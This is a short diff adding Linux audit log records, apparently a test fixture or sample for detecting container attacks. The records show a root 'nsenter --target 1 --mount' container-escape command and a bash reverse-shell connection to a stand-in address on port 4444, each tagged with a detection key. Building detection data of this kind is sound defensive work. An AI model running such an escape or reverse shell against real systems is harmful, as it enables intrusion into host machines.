@@ -1,0 +1,7 @@
+type=SYSCALL msg=audit(1734048100.412:1042): arch=c000003e syscall=59 success=yes exit=0 a0=55b3c012 a1=55b3c040 a2=55b3c090 a3=0 items=2 ppid=2100 pid=2184 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=1 comm="nsenter" exe="/usr/bin/nsenter" key="container_escape"
+type=EXECVE msg=audit(1734048100.412:1042): argc=4 a0="nsenter" a1="--target" a2="1" a3="--mount"
+type=CWD msg=audit(1734048100.412:1042): cwd="/app"
+type=PATH msg=audit(1734048100.412:1042): item=0 name="/proc/1/ns/mnt" inode=4026531840 dev=00:04 mode=0100444 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+type=PROCTITLE msg=audit(1734048100.412:1042): proctitle=6E73656E746572002D2D7461726765740031002D2D6D6F756E74
+type=SYSCALL msg=audit(1734048105.900:1043): arch=c000003e syscall=42 success=yes exit=0 a0=3 a1=7fff2a01 a2=10 a3=0 items=0 ppid=2100 pid=2185 auid=1000 uid=101 gid=101 euid=101 suid=101 fsuid=101 egid=101 sgid=101 fsgid=101 tty=(none) ses=1 comm="bash" exe="/bin/bash" key="reverse_shell"
+type=SOCKADDR msg=audit(1734048105.900:1043): saddr=0200115CC633642A0000000000000000
